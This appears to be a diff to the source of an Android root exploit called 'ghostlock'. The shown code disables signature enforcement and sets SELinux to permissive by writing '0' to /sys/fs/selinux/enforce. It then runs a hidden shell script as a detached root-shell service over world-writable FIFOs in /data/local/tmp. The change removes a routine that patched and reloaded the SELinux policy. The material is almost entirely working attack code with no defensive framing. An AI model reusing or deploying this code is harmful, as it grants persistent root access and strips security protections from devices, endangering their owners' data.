@@ -894,35 +894,6 @@ static void disable_sig_enforce(void) {
   pr_warning("W1b: sig_enforce not verified off\n");
 }
 
-static void fix_selinux_policy(void) {
-  static const char fix_script[] =
-    "#!/system/bin/sh\n"
-    "P=/sys/fs/selinux/policy\n"
-    "L=/sys/fs/selinux/load\n"
-    "T=/data/local/tmp/.ghostlock_policy.bin\n"
-    "cp $P $T 2>/dev/null || exit 1\n"
-    "SZ=$(wc -c < $T)\n"
-    "[ \"$SZ\" -gt 20 ] || exit 1\n"
-    "ID_LEN=$(dd if=$T bs=1 skip=4 count=4 2>/dev/null | od -A n -t u4 | tr -d ' ')\n"
-    "CO=$((4 + 4 + ID_LEN + 4))\n"
-    "CFG=$(dd if=$T bs=1 skip=$CO count=4 2>/dev/null | od -A n -t u4 | tr -d ' ')\n"
-    "NEW=$(( CFG | 0xC0000000 ))\n"
-    "if [ \"$NEW\" != \"$CFG\" ]; then\n"
-    "  printf '\\\\x%02x\\\\x%02x\\\\x%02x\\\\x%02x' "
-      "$((NEW & 0xFF)) $(((NEW>>8) & 0xFF)) $(((NEW>>16) & 0xFF)) $(((NEW>>24) & 0xFF))"
-      " | dd of=$T bs=1 seek=$CO conv=notrunc 2>/dev/null\n"
-    "fi\n"
-    "cat $T > $L 2>/dev/null\n"
-    "rm -f $T\n";
-  int sfd = open("/data/local/tmp/.ghostlock_fixpol.sh", O_WRONLY | O_CREAT | O_TRUNC, 0755);
-  if (sfd < 0) { pr_info("fix_policy: write script failed errno=%d\n", errno); return; }
-  write(sfd, fix_script, strlen(fix_script));
-  close(sfd);
-  int ret = system("su -c 'sh /data/local/tmp/.ghostlock_fixpol.sh' 2>/dev/null");
-  unlink("/data/local/tmp/.ghostlock_fixpol.sh");
-  pr_info("fix_policy: script exit=%d\n", ret);
-}
-
 static void slab_drain(void) {
   struct timespec up;
   clock_gettime(CLOCK_BOOTTIME, &up);
@@ -946,13 +917,17 @@ static void slab_drain(void) {
 }
 
 static void write_root_script(void) {
+  unlink("/data/local/tmp/.ghostlock_root.in");
+  unlink("/data/local/tmp/.ghostlock_root.out");
+  unlink("/data/local/tmp/.ghostlock_root.ready");
   int sfd = open("/data/local/tmp/.ghostlock_root.sh", O_WRONLY|O_CREAT|O_TRUNC, 0755);
   if (sfd < 0) return;
   const char *script =
     "#!/system/bin/sh\n"
     "IN=/data/local/tmp/.ghostlock_root.in\n"
     "OUT=/data/local/tmp/.ghostlock_root.out\n"
-    "rm -f $IN $OUT\n"
+    "READY=/data/local/tmp/.ghostlock_root.ready\n"
+    "rm -f $IN $OUT $READY\n"
     "mkfifo $IN $OUT || exit 1\n"
     "chmod 666 $IN $OUT\n"
     "exec 3<>$IN\n"
@@ -960,6 +935,7 @@ static void write_root_script(void) {
     "exec 0<&3\n"
     "exec 1>&4\n"
     "exec 2>&4\n"
+    ": > $READY\n"
     "echo '[+] root shell pid='$$ 'uid='$(id -u)\n"
     "echo '[*] ctx='$(cat /proc/self/attr/current 2>/dev/null)\n"
     "grep -E '^(Uid|Gid|CapEff):' /proc/self/status 2>/dev/null\n"
@@ -1101,6 +1077,7 @@ static void child_main(struct child_pipes *p) {
 
   pid_t gc = fork();
   if (gc == 0) {
+    setsid();
     /* The forked child gets cred == real_cred (copy_creds), so commit_creds
      * inside setresuid/setcon is legal here.  Doing this in the W2 child
      * itself trips BUG_ON(task->cred != task->real_cred). */
@@ -1147,11 +1124,17 @@ static void child_main(struct child_pipes *p) {
 
     int efd = open("/sys/fs/selinux/enforce", O_WRONLY);
     if (efd >= 0) { write(efd, "0", 1); close(efd); }
+    /* Release the exploit's stdout pipe so the app sees the run finish and
+     * can attach to the root FIFOs. */
+    int nfd = open("/dev/null", O_RDWR);
+    if (nfd >= 0) {
+      dup2(nfd, 0); dup2(nfd, 1); dup2(nfd, 2);
+      if (nfd > 2) close(nfd);
+    }
     execl("/system/bin/sh", "sh", "/data/local/tmp/.ghostlock_root.sh", NULL);
     _exit(1);
   }
-  if (gc > 0) waitpid(gc, NULL, 0);
-  _exit(0);
+  _exit(gc > 0 ? 0 : 1);
 }
 
 static pid_t spawn_child(struct child_pipes *p) {
@@ -1238,17 +1221,7 @@ int run_exploit(int argc, char **argv) {
   if (root_child_done) {
     pr_success("UMH root done — skipping W2\n");
     TIMER("exploit complete (UMH)");
-    pr_info("waiting for su...\n");
-    for (int i = 0; i < 60; i++) {
-      if (system("su -c 'id' > /dev/null 2>&1") == 0) {
-        pr_success("su ready, fixing SELinux policy\n");
-        fix_selinux_policy();
-        system("su -c 'setenforce 1' > /dev/null 2>&1");
-        pr_success("sepolicy fix done\n");
-        break;
-      }
-      sleep(1);
-    }
+    pr_info("root shell service is running\n");
     return 0;
   }
 
